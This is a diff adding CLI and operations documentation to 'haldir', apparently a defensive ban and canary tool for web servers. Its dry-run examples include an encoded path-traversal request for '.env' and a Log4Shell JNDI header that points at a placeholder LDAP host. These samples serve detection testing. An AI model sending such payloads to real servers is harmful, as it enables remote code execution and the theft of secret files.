@@ -18,6 +18,15 @@ The single `haldir` binary handles initialization, daemon execution, validation,
 | `haldir validate-config` | `--config <path>` | Parse and validate TOML without binding sockets |
 | `haldir canary generate` | `--kind route\|aws-key\|bearer\|api-key\|mcp-tool\|semantic\|ssh-pubkey`, `--config <path>`, `--pubkey <sha256>` | Mint and persist a canary artifact in SQLite |
 | `haldir canary revoke` | `--id <16-hex-id>`, `--config <path>` | Revoke an active canary by its 16-char hex ID |
+| `haldir canary list` | `--config <path>`, `--json` | List all registered canaries (active and revoked) without leaking secrets |
+| `haldir bans list` | `--config <path>`, `--json` | List active bans from the live daemon (falling back to SQLite WAL) |
+| `haldir unban` / `haldir bans unban` | `<ip>`, `--config <path>`, `--json` | Unban an IP immediately in SQLite WAL and the live daemon `BanTable` |
+| `haldir bans dead-letters` | `--config <path>`, `--limit 50`, `--json` | Inspect outbox rows that exhausted retries and entered `dead_letter` |
+| `haldir bans requeue-dead-letters` | `--config <path>` | Requeue all `dead_letter` outbox rows back to `pending` for immediate retry |
+| `haldir check` | `--config <path>`, `--uri <uri>`, `--header "K: V"`, `--ip <ip>`, `--json` | Offline dry-run tester for allowlist, canonicalizer, canaries, and exploit traps |
+| `haldir test-alert` | `--config <path>` | Send a synthetic connectivity test to the configured Slack/Discord/OCSF webhook |
+| `haldir emit-bait` | `--format html\|nginx\|caddy\|wordpress\|laravel\|express\|nextjs\|fastapi\|django\|go\|spring\|aspnet\|rails`, `--config <path>`, `--output <path>` | Generate a passive AI-agent canary bait snippet for any backend stack or proxy |
+| `haldir emit-wp-plugin` | `--config <path>`, `--output <path>` | Shorthand alias for `haldir emit-bait --format wordpress` (`haldir-canary-comment.php`) |
 | `haldir top` | `--config`, `--metrics-url`, `--sqlite-path`, `--interval-ms 1000`, `--once`, `--demo`, `--demo-steps 90` | Live 4-tab SOC TUI, snapshot mode, or zero-LLM demo |
 | `haldir report` | `--config`, `--sqlite-path`, `--actor`, `--format markdown\|json`, `--since-hours 0`, `--limit 5000`, `--output` | Generate per-attacker kill-chain and SOC ROI report |
 | `haldir sim` | `--seeds <n>`, `--ticks <n>`, `--seed 1`, `--mode standalone\|inline` | Run deterministic fault-injected simulation testing (DST) |
@@ -27,7 +36,54 @@ The single `haldir` binary handles initialization, daemon execution, validation,
 haldir init --profile wordpress --output /etc/haldir/haldir.toml --data-dir /var/lib/haldir
 haldir validate-config --config /etc/haldir/haldir.toml
 haldir canary generate --kind aws-key --config /etc/haldir/haldir.toml
+haldir canary list --config /etc/haldir/haldir.toml
 haldir canary revoke --id 0123456789abcdef --config /etc/haldir/haldir.toml
+```
+
+<span id="day2-ops" />
+
+## Day-2 Operations, Health Probes & Tetragon UDS
+
+Inspect live bans, unban false positives without restarting, dry-run detection rules offline, verify alerting sinks, and generate WordPress `mu-plugin` canary traps.
+
+```bash title="Day-2 operator commands"
+# Live ban inspection (queries /_haldir/admin/bans, falls back to SQLite WAL)
+haldir bans list --config /etc/haldir/haldir.toml
+haldir unban 203.0.113.42 --config /etc/haldir/haldir.toml
+
+# Inspect and requeue failed enforcement outbox deliveries
+haldir bans dead-letters --config /etc/haldir/haldir.toml --limit 50
+haldir bans requeue-dead-letters --config /etc/haldir/haldir.toml
+
+# Offline dry-run check against allowlists, path canonicalizer, canaries, and exploit traps
+haldir check --config /etc/haldir/haldir.toml --uri "/%252e%252e/.env"
+haldir check --config /etc/haldir/haldir.toml --uri "/search?q=1" --header 'User-Agent: ${jndi:ldap://192.0.2.1/a}'
+
+# Test configured Slack, Discord, or OCSF alert sink (supports *_env and alert_auth_header_env)
+haldir test-alert --config /etc/haldir/haldir.toml
+
+# Emit passive HTML/header canary bait for ANY backend stack (13 formats: html, nginx, caddy, wordpress, laravel, express, nextjs, fastapi, django, go, spring, aspnet, rails)
+haldir emit-bait --format express --config /etc/haldir/haldir.toml
+haldir emit-bait --format nginx --config /etc/haldir/haldir.toml --output /etc/nginx/snippets/haldir-bait.conf
+haldir emit-bait --format wordpress --config /etc/haldir/haldir.toml \
+  --output /var/www/html/wp-content/mu-plugins/haldir-canary-comment.php
+```
+
+The control-plane admin listener (`http.admin_listen_addr`, default `127.0.0.1:9090`) also exposes lightweight health probes alongside `/metrics`:
+
+| Endpoint | Purpose |
+| --- | --- |
+| `GET /healthz` | Process liveness probe (`200 OK`) for systemd, load balancers, and Kubernetes `livenessProbe` |
+| `GET /readyz` | Readiness probe verifying active listeners and SQLite WAL availability for `readinessProbe` |
+| `GET /_haldir/admin/bans` | JSON list of currently active in-memory bans |
+| `POST /_haldir/admin/unban` | Immediate live unban (`{"ip":"..."}`, signed with `X-Haldir-Signature-256` when `HALDIR_INGEST_SECRET` is set) |
+
+For Kubernetes DaemonSets running Cilium Tetragon on a local Unix domain socket, point `tetragon.grpc_endpoint` at a `unix://` URI:
+
+```toml title="haldir.toml (Tetragon local Unix socket)"
+[tetragon]
+enabled = true
+grpc_endpoint = "unix:///var/run/cilium/tetragon/tetragon.sock"
 ```
 
 <span id="top" />
